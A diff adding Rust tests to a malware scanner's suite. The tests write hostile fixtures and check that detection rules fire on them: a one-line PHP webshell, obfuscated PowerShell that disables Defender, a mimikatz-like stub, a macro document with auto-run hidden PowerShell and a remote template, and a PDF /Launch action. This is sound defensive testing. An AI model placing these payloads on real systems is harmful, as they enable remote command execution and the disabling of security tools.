@@ -364,3 +364,134 @@ fn test_upgraded_edr_c2_intel_and_ml_packer_scoring() {
     assert!(verdict.probability >= 0.95, "Packed injector with overlay must score >=95%");
     assert!(verdict.risk_points >= 50);
 }
+
+fn rule_ids(report: &ghost_engine::ScanReport) -> Vec<String> {
+    report.alerts.iter().map(|a| a.rule_id.clone()).collect()
+}
+
+#[test]
+fn test_yara_lite_builtin_packs_through_scanner() {
+    let dir = temp_test_dir("yara_scan");
+    let scanner = StaticScanner::new(RuleSet::default(), 7.45, Vec::new(), 85);
+    assert!(scanner.pattern_rule_count() >= 40, "embedded YARA-lite packs must load");
+
+    // PHP webshell → critical YARA hit with evidence in the description
+    let shell = dir.join("upload.php");
+    fs::write(&shell, b"<?php if(isset($_REQUEST['c'])){ system($_REQUEST['c']); } ?>").unwrap();
+    let rep = scanner.scan_file(&shell).unwrap();
+    let hit = rep
+        .alerts
+        .iter()
+        .find(|a| a.rule_id == "YARA-Ghost_Webshell_PHP_Request_Exec")
+        .expect("webshell must match YARA pack");
+    assert_eq!(hit.severity, Severity::Critical);
+    assert!(hit.description.contains("$exec@0x"), "alert must carry string evidence");
+    assert!(rep.composite_risk_score >= 85);
+
+    // XOR-encrypted PE stub hidden inside a .dat blob
+    let blob = dir.join("update.dat");
+    let mut payload = vec![0u8; 64];
+    payload.extend(b"This program cannot be run in DOS mode".iter().map(|b| b ^ 0x37));
+    fs::write(&blob, &payload).unwrap();
+    assert!(rule_ids(&scanner.scan_file(&blob).unwrap()).contains(&"YARA-Ghost_PE_XOR_Encoded_Executable".to_string()));
+
+    // Custom rule set replaces the built-ins
+    let custom = ghost_engine::PatternRuleSet::compile(
+        r#"rule Corp_Canary { meta: severity = "low" strings: $a = "CORP-CANARY-7731" condition: $a }"#,
+    )
+    .unwrap();
+    let scanner2 = StaticScanner::new(RuleSet::default(), 7.45, Vec::new(), 85).with_pattern_rules(std::sync::Arc::new(custom));
+    let canary = dir.join("notes.txt");
+    fs::write(&canary, b"ref CORP-CANARY-7731").unwrap();
+    let rep2 = scanner2.scan_file(&canary).unwrap();
+    let a = rep2.alerts.iter().find(|a| a.rule_id == "YARA-Corp_Canary").expect("custom rule");
+    assert_eq!(a.verdict, Verdict::AlertOnly, "low severity rules default to alert-only");
+
+    let _ = fs::remove_dir_all(&dir);
+}
+
+#[test]
+fn test_yara_runs_on_decoded_script_layers_and_archives() {
+    use std::io::Write;
+    let dir = temp_test_dir("yara_layers");
+    let scanner = StaticScanner::new(RuleSet::default(), 7.45, Vec::new(), 85);
+
+    // Defender tampering hidden as [char] codes: only visible after de-obfuscation.
+    let hidden = "Set-MpPreference -DisableRealtimeMonitoring $true";
+    let mut ps = String::from("$c = ");
+    for ch in hidden.chars() {
+        ps.push_str(&format!("[char]{}+", ch as u32));
+    }
+    ps.push_str("''; iex $c");
+    let script = dir.join("tune.ps1");
+    fs::write(&script, ps).unwrap();
+    let ids = rule_ids(&scanner.scan_file(&script).unwrap());
+    assert!(ids.contains(&"YARA-Ghost_PS_Defender_Tampering".to_string()), "{:?}", ids);
+    assert!(ids.contains(&"GHOST-SCRIPT-HEUR".to_string()), "{:?}", ids);
+
+    // PE with injection strings inside a ZIP → YARA on inner entries
+    let zip_path = dir.join("tools.zip");
+    let mut w = zip::ZipWriter::new(fs::File::create(&zip_path).unwrap());
+    w.start_file("kiwi.exe", zip::write::SimpleFileOptions::default()).unwrap();
+    w.write_all(b"MZ\x90\x00 gentilkiwi sekurlsa::logonpasswords mimikatz").unwrap();
+    w.finish().unwrap();
+    let rep = scanner.scan_file(&zip_path).unwrap();
+    let inner = rep
+        .alerts
+        .iter()
+        .find(|a| a.rule_id == "YARA-Ghost_Mimikatz_Binary")
+        .expect("YARA must inspect archive entries");
+    assert!(inner.title.contains("Inside Archive: kiwi.exe"));
+
+    let _ = fs::remove_dir_all(&dir);
+}
+
+#[test]
+fn test_weaponized_documents_through_scanner() {
+    use std::io::Write;
+    let dir = temp_test_dir("docs");
+    let scanner = StaticScanner::new(RuleSet::default(), 7.45, Vec::new(), 85);
+
+    let docm = dir.join("invoice.docm");
+    let mut w = zip::ZipWriter::new(fs::File::create(&docm).unwrap());
+    let opts = zip::write::SimpleFileOptions::default();
+    w.start_file("[Content_Types].xml", opts).unwrap();
+    w.write_all(b"<Types/>").unwrap();
+    w.start_file("word/vbaProject.bin", opts).unwrap();
+    w.write_all(b"Attribute VB_Name = \"ThisDocument\"\nSub Document_Open()\nCreateObject(\"WScript.Shell\").Run \"powershell -w hidden\"\nEnd Sub").unwrap();
+    w.start_file("word/_rels/settings.xml.rels", opts).unwrap();
+    w.write_all(br#"<Relationships><Relationship Id="r1" Type="http://schemas.openxmlformats.org/officeDocument/2006/relationships/attachedTemplate" Target="http://203.0.113.9/t.dotm" TargetMode="External"/></Relationships>"#).unwrap();
+    w.finish().unwrap();
+
+    let rep = scanner.scan_file(&docm).unwrap();
+    let ids = rule_ids(&rep);
+    assert!(ids.contains(&"GHOST-DOC-MACRO-AUTOEXEC".to_string()), "{:?}", ids);
+    assert!(ids.contains(&"GHOST-DOC-TEMPLATE-INJECTION".to_string()), "{:?}", ids);
+    assert!(rep.composite_risk_score >= 85);
+
+    let pdf = dir.join("statement.pdf");
+    fs::write(&pdf, b"%PDF-1.7\n1 0 obj << /Type /Catalog /OpenAction << /S /Launch /F (cmd.exe) /P (/c calc) >> >> endobj\n%%EOF").unwrap();
+    assert!(rule_ids(&scanner.scan_file(&pdf).unwrap()).contains(&"GHOST-PDF-LAUNCH".to_string()));
+
+    let _ = fs::remove_dir_all(&dir);
+}
+
+#[test]
+fn test_new_layers_keep_benign_files_clean() {
+    let dir = temp_test_dir("benign");
+    let scanner = StaticScanner::new(RuleSet::default(), 7.45, Vec::new(), 85);
+    let samples: &[(&str, &[u8])] = &[
+        ("build.sh", b"#!/bin/sh\nset -e\ncargo build --release\ncp target/release/app /usr/local/bin/\necho ok\n"),
+        ("deploy.ps1", b"param([string]$Env='prod')\nWrite-Host \"Deploying to $Env\"\nGet-ChildItem -Path .\\dist | Copy-Item -Destination \\\\srv\\share\n"),
+        ("app.py", b"import socket\nimport subprocess\n\ndef ping(host):\n    return subprocess.call(['ping', '-c', '1', host])\n"),
+        ("index.html", b"<html><body><script>document.title='Hello';</script></body></html>"),
+        ("report.pdf", b"%PDF-1.4\n1 0 obj << /Type /Catalog /Pages 2 0 R >> endobj\n%%EOF"),
+    ];
+    for (name, body) in samples {
+        let p = dir.join(name);
+        fs::write(&p, body).unwrap();
+        let rep = scanner.scan_file(&p).unwrap();
+        assert!(rep.alerts.is_empty(), "{} must stay clean, got {:?}", name, rule_ids(&rep));
+    }
+    let _ = fs::remove_dir_all(&dir);
+}
